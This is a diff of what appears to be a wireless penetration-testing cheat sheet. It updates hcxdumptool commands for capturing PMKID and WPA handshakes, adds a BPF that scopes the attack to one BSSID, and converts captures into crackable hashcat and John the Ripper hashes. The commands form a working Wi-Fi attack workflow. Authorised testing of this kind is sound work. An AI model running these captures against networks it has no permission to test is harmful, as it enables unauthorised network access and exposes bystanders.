@@ -17,27 +17,26 @@ sudo airodump-ng -c <CH> --bssid <BSSID> -w cap --output-format pcap,csv,netxml 
 tshark -r cap-01.cap -Y "wlan.rsn.capabilities" -T fields -e wlan.rsn.capabilities.mfpc -e wlan.rsn.capabilities.mfpr
 ```
 
-## 2. Client-less PMKID (hcxdumptool 6.x + hcxtools)
+## 2. Client-less PMKID (hcxdumptool 6.3+ / 7.x + hcxtools)
 
 ```bash
-# hcxdumptool >= 6.3 sets channel/band ITSELF — do NOT pre-lock with airmon.
-#   Flag renames seen across 6.x:  --enable_status -> --rds ,  status line dropped in 6.3.1.
-#   Filter flags (--filterlist_ap / --filtermode / --bpfc) have moved between releases.
-#   ALWAYS run `hcxdumptool --help` on the installed build first.
+# hcxdumptool 6.3+ (current: 7.x) takes the plain interface and sets monitor mode, channel and
+# MAC itself: do NOT run airmon-ng first; stop NetworkManager / wpa_supplicant on that card.
+# 6.3.0 removed --do_rcascan, --enable_status, --filterlist_ap/--filtermode, --gpsd/--nmea and -o.
+# Scope is now a Berkeley Packet Filter: --bpfc compiles it, --bpf loads it. Channels carry a band
+# letter (a = 2.4 GHz, b = 5 GHz, c = 6 GHz): 6a, 36b. Confirm with `hcxdumptool -h` on your build.
 
-# which channels are busy (RCA scan) before targeting
-sudo hcxdumptool -i wlan0mon --do_rcascan
+# survey (radio channel assessment): what is in range, no attack
+sudo hcxdumptool -i wlan0 --rcascan=active --rds=1 -F
 
-# capture PMKID + handshakes to pcapng
-sudo hcxdumptool -i wlan0mon -w dump.pcapng --rds=1
+# SCOPE DISCIPLINE: compile a BPF for the in-scope BSSID (lowercase hex, no colons)
+hcxdumptool --bpfc="wlan addr1 112233445566 or wlan addr2 112233445566 or wlan addr3 112233445566 or type mgt subtype probereq" > scope.bpf
+# without --bpf the tool attacks every AP it hears and warns "BPF is unset"
 
-# SCOPE DISCIPLINE: restrict to in-scope BSSIDs (one per line, up to 256)
-sudo hcxdumptool -i wlan0mon -w dump.pcapng --filterlist_ap=scope.txt --filtermode=2
-# filtermode=2 = attack ONLY the listed APs (bystander-safe). BPF alternative:
-sudo hcxdumptool -i wlan0mon -w dump.pcapng --bpfc=filter.bpf
-
-# GPS wardriving (scope/location logging)
-sudo hcxdumptool -i wlan0mon -w dump.pcapng --gpsd --nmea=track.nmea
+# capture PMKID + handshakes on the target channel, live status display
+sudo hcxdumptool -i wlan0 -c 6a --rds=1 --bpf=scope.bpf -w dump.pcapng
+#   --disable_disassociation  no disassociation frames (passive handshake only)
+#   --proberesponsetx=0       do not answer probe requests
 ```
 
 ## 3. Convert & filter (hcxtools)
@@ -47,8 +46,8 @@ sudo hcxdumptool -i wlan0mon -w dump.pcapng --gpsd --nmea=track.nmea
 hcxpcapngtool -o hash.hc22000 dump.pcapng
 # rescue marginal EAPOL captures (replay-counter / nonce mismatches)
 hcxpcapngtool --nonce-error-corrections=8 -o hash.hc22000 dump.pcapng
-# also emit a JtR line and an ESSID list
-hcxpcapngtool -o hash.hc22000 -j hash.22000.jtr -E essids.txt dump.pcapng
+# also emit an ESSID wordlist (-E) and a legacy JtR file (--john)
+hcxpcapngtool -o hash.hc22000 -E essids.txt --john=hash.john dump.pcapng
 
 # isolate a single target from a mixed capture
 hcxhashtool -i hash.hc22000 --essid "TargetNet"     -o target.hc22000
